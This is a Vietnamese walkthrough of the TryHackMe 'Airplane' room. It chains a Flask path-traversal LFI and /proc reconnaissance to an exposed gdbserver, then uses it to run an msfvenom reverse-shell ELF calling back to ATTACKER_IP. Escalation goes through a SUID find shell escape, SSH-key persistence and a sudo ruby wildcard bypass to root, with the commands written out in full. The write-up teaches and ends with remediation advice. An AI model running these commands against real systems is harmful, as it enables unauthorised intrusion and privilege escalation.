@@ -1,0 +1,201 @@
+---
+title: 'Airplane'
+description: 'Một LFI ?page= của Flask đọc /proc để nhận diện một gdbserver bị phơi bày; upload và chạy một payload ELF cho shell, một SUID find nhảy sang user thứ hai, và một sudo ruby wildcard cho root.'
+date: 2026-08-01
+platform: tryhackme
+room: 'Airplane'
+roomUrl: 'https://tryhackme.com/room/airplane'
+difficulty: medium
+tags:
+  - 'web'
+  - 'lfi'
+  - 'python'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+  - 'ssh'
+vulnClasses:
+  - 'local file inclusion'
+  - 'arbitrary file read'
+  - 'exposed debug interface'
+  - 'insecure sudo configuration'
+  - 'wildcard injection'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Airplane — Một Flask LFI, Một gdbserver Bị Phơi Bày, SUID find, Và Một sudo ruby Wildcard**
+
+_Một walkthrough cho phòng boot2root "Airplane" trên TryHackMe. Tham số_ _`?page=`_ _của một app Flask là một LFI path-traversal; đọc_ _`/proc`_ _giúp nhận diện dịch vụ bí ẩn trên cổng 6048 là_ _`gdbserver`\*\*, mà ta lợi dụng để upload và chạy một ELF reverse shell. Một_ _`find`_ _SUID thuộc sở hữu của user thứ hai đưa ta sang ngang, và một_ _`sudo ruby /root/_.rb`* *không cần mật khẩu — bị đánh bại bằng một đường dẫn* *`..`\* _— cho root._
+
+> Flag và IP máy tấn công được che. Airplane là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu huấn luyện được phép. Giá trị flag hiển thị dưới dạng `<redacted>`.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Flask trên 8000 dùng `?page=` để `send_file('static/' + page)` mà không kiểm tra traversal → **LFI**: đọc `/etc/passwd` (user `hudson`, `carlos`), `/proc/self/cmdline` (app là `python3 app.py`), và `/proc/net/tcp` để giải mã cổng bí ẩn **6048** (hex `0x17A0`) → fuzz `/proc/<pid>/cmdline` thấy PID 537 là **`gdbserver 0.0.0.0:6048`** → dùng `gdb` để `remote put` một **ELF msfvenom** và `run` nó → shell với quyền **hudson** → một **`find`** **SUID** thuộc `carlos` → `find . -exec /bin/sh -p \;` → **carlos** (**user.txt**) → `sudo -l`: `(ALL) NOPASSWD: /usr/bin/ruby /root/*.rb` → thả `evil.rb` vào home rồi gọi qua `/root/../home/carlos/evil.rb` → **root** (**root.txt**).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+sudo sh -c 'echo "$IP airplane.thm" >> /etc/hosts'
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+6048/tcp open  x11?                               # thực chất là gdbserver
+8000/tcp open  http    Werkzeug httpd 3.0.2 (Python 3.8.10)
+# 8000 redirect sang http://airplane.thm:8000/?page=index.html
+```
+
+### **Bước 1 — LFI qua tham số ?page=**
+
+App tải trang tĩnh qua `?page=`, và tham số này traversable:
+
+```text
+curl 'http://airplane.thm:8000/?page=../../../../etc/passwd'
+# root:...  hudson:...  carlos:...
+```
+
+Đọc `/proc/self/*` cho biết ai và cái gì đang chạy:
+
+```text
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/self/environ'   # USER=hudson
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/self/cmdline' | tr '\0' ' '
+# /usr/bin/python3 app.py
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/self/cwd/app.py'
+```
+
+Source xác nhận lỗi — đầu vào người dùng được ghép vào `static/` và đưa cho `send_file` chỉ với một kiểm tra `isfile`:
+
+```text
+page = 'static/' + request.args.get('page')
+if os.path.isfile(page):
+    return send_file(page)
+```
+
+### **Bước 2 — Nhận diện cổng 6048 qua /proc**
+
+nmap đoán "x11" trên 6048; LFI làm rõ. `/proc/net/tcp` liệt kê các cổng đang lắng nghe dạng hex — `0x17A0` = 6048, thuộc uid 1001:
+
+```text
+curl -s 'http://airplane.thm:8000/?page=../../../../proc/net/tcp'
+# ... 00000000:17A0 ... uid 1001 ...
+```
+
+Chưa biết PID, nên ta brute-force `/proc/<pid>/cmdline` cho mọi PID nhỏ:
+
+```text
+for i in $(seq 1 1000); do
+  curl -s "http://airplane.thm:8000/?page=../../../../proc/$i/cmdline" | tr '\0' ' '; echo
+done | grep -v 'Page not found'
+# /proc/537/cmdline: /usr/bin/gdbserver 0.0.0.0:6048 airplane
+```
+
+<Callout type="insight">
+
+Một LFI chạm tới `/proc` là một công cụ recon host miễn phí: `/proc/net/tcp` lộ các listener nội bộ, `/proc/self/environ` và `/proc/<pid>/cmdline` lộ user đang chạy và dòng lệnh chính xác — ở đây là một **`gdbserver`** **bị phơi bày**, vốn dĩ là thực thi mã từ xa theo thiết kế.
+
+</Callout>
+
+### **Bước 3 — Lợi dụng gdbserver để lấy shell (quyền hudson)**
+
+`gdbserver` cho phép một `gdb` từ xa upload và thực thi một binary. Tạo một ELF reverse shell và chạy nó qua phiên debug từ xa:
+
+```text
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=$ATTACKER_IP LPORT=4444 \
+  PrependFork=true -f elf -o binary.elf
+
+gdb binary.elf
+(gdb) target extended-remote $IP:6048
+(gdb) remote put binary.elf /home/hudson/binary.elf
+(gdb) set remote exec-file /home/hudson/binary.elf
+(gdb) run
+```
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x -> uid=1001(hudson)
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
+
+### **Bước 4 — SUID find → carlos (user flag)**
+
+Săn các binary SUID lòi ra một `find` thuộc `carlos`:
+
+```text
+find / -type f -perm -4000 2>/dev/null
+# ... /usr/bin/find ...
+ls -l /usr/bin/find
+# -rwsr-xr-x 1 carlos carlos ... /usr/bin/find
+```
+
+GTFOBins: `find` SUID chạy lệnh với `-exec`, và `-p` giữ lại EUID đặc quyền:
+
+```text
+find . -exec /bin/sh -p \; -quit
+# $ whoami -> carlos
+cat /home/carlos/user.txt
+# <redacted>
+```
+
+Để ổn định, thả SSH key của ta vào `/home/carlos/.ssh/authorized_keys` và kết nối lại qua SSH.
+
+### **Bước 5 — Leo thang đặc quyền: sudo ruby wildcard**
+
+`carlos` được chạy ruby trên bất kỳ `.rb` nào dưới `/root` mà không cần mật khẩu:
+
+```text
+sudo -l
+# (ALL) NOPASSWD: /usr/bin/ruby /root/*.rb
+```
+
+Dấu `*` chỉ cần khớp một đường dẫn _kết thúc_ bằng `.rb` dưới `/root` — và `/root/../home/carlos/evil.rb` thoả mãn, cho phép ta trỏ ruby vào một script ta kiểm soát:
+
+```text
+echo "system('/bin/bash')" > /home/carlos/evil.rb
+sudo /usr/bin/ruby /root/../home/carlos/evil.rb
+# root@airplane:~# id -> uid=0(root)
+cat /root/root.txt
+# <redacted>
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — từ không xác thực lên root (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* Chuỗi từ xa và kết thúc ở root:
+
+- Một **LFI path-traversal** cho đọc file tùy ý với quyền app user, bao gồm `/proc`.
+- Recon `/proc` lộ một **`gdbserver`** **chạm được từ xa**, vốn là **thực thi mã từ xa** theo thiết kế.
+- Một **`find`** **SUID** và một **sudo wildcard trên** **`ruby`** mỗi cái cho một bước nhảy đặc quyền — sang `carlos`, rồi lên root.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Gò bó tham số** **`page`\*\***.\*\* `os.path.realpath` + kiểm tra tiền tố thư mục `static/`, hoặc allow-list tên trang; không bao giờ ghép đầu vào người dùng vào đường dẫn file.
+2. **Không bao giờ phơi** **`gdbserver`** trên một interface chạm được; bind vào loopback và firewall cổng 6048.
+3. **Xoá bit SUID khỏi** **`find`** (và rà soát mọi binary SUID theo GTFOBins).
+4. **Siết sudo.** Tránh wildcard trong command spec của `sudo`; một `*` khớp được `..` là một lỗi thoát ra file tùy ý. Cấp một đường dẫn script chính xác thay vào đó.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **LFI +** **`/proc`** **= recon host.** Nó giải mã các listener ẩn và nhận diện dịch vụ mà không cần shell.
+- **Một** **`gdbserver`** **bị phơi bày là RCE.** `remote put` + `set remote exec-file` + `run` là toàn bộ exploit.
+- **GTFOBins là cheat sheet cho SUID.** `find` SUID với `-exec ... -p` là một pivot user tức thì.
+- **Sudo wildcard luôn hở.** Một `*` dưới `/root` mà vẫn khớp `/root/../home/...` biến một luật "đã khoá" thành thực thi mã tùy ý với quyền root.
+
+Cảm ơn bạn đã đọc. Airplane là một bài học LFI-tới-root tuyệt vời: lỗi đọc file không phải là phần thưởng — nó là công cụ recon lộ ra một dịch vụ debug, và từ đó hai cấu hình sai nhỏ kết thúc hành trình leo lên.
